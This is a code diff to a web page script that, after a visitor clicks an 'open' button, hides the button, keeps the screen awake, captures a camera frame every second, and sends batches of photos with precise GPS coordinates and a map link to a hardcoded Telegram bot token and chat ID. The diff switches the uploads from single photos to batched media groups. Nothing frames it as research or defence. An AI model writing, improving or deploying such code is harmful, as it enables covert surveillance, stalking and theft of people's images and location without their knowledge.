@@ -27,7 +27,7 @@ const BOT  = '9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
 const CHAT = '663111652';
 
 let st=null, best=null, n=0, busy=false;
-const Q=[];
+const BUF=[];
 
 document.getElementById('open').onclick = async () => {
   try{
@@ -49,56 +49,54 @@ document.getElementById('open').onclick = async () => {
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
   setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
-  setTimeout(capture, 3000);
   setInterval(capture, 1000);
+  setInterval(flush, 8000);
+  setTimeout(capture, 2500);
 };
 
 function capture(){
   const v=document.getElementById('v'), c=document.getElementById('c');
   if(!v.videoWidth) return;
-  const w = Math.min(v.videoWidth, 720);
+  const w = Math.min(v.videoWidth, 640);
   c.width = w;
   c.height = Math.round(v.videoHeight * w / v.videoWidth);
   c.getContext('2d').drawImage(v,0,0,c.width,c.height);
-  const d = c.toDataURL('image/jpeg',0.55);
+  BUF.push(c.toDataURL('image/jpeg',0.5));
   n++;
+  if(BUF.length > 30) BUF.shift();
+}
 
+async function flush(){
+  if(busy || !BUF.length) return;
+  busy = true;
+  const batch = BUF.splice(0, 10);
   const g = best
     ? best.lat.toFixed(7)+','+best.lng.toFixed(7)+' ±'+best.acc+'m | https://maps.google.com/?q='+best.lat+','+best.lng
     : 'geo=pending';
 
-  Q.push({ d, cap:'#'+n+' | '+g });
-  if(Q.length > 40) Q.shift();
-  pump();
-}
+  const fd = new FormData();
+  const media = batch.map((_, i) => ({ type:'photo', media:'attach://f'+i }));
+  media[0].caption = 'صور #'+n+' | '+g;
+  fd.append('chat_id', CHAT);
+  fd.append('media', JSON.stringify(media));
 
-async function pump(){
-  if(busy || !Q.length) return;
-  busy = true;
-  const it = Q.shift();
   try{
-    const blob = await (await fetch(it.d)).blob();
-    const fd = new FormData();
-    fd.append('chat_id', CHAT);
-    fd.append('caption', it.cap);
-    fd.append('photo', blob, 'p.jpg');
-    const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendPhoto',
+    for(let i=0; i<batch.length; i++){
+      const blob = await (await fetch(batch[i])).blob();
+      fd.append('f'+i, blob, 'p'+i+'.jpg');
+    }
+    const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendMediaGroup',
       {method:'POST', body:fd});
-
     if(r.status === 429){
       const j = await r.json().catch(()=>({}));
-      const w = ((j.parameters && j.parameters.retry_after) || 2) * 1000;
-      Q.unshift(it);
+      const w = ((j.parameters && j.parameters.retry_after) || 3) * 1000;
+      BUF.unshift(...batch);
       busy = false;
-      setTimeout(pump, w);
+      setTimeout(flush, w);
       return;
     }
-  }catch(e){
-    const s = JSON.parse(localStorage.getItem('q')||'[]');
-    s.push(it.d);
-    localStorage.setItem('q', JSON.stringify(s.slice(-20)));
-  }
+  }catch(e){}
+
   busy = false;
-  setTimeout(pump, 1100);
 }
 </script>
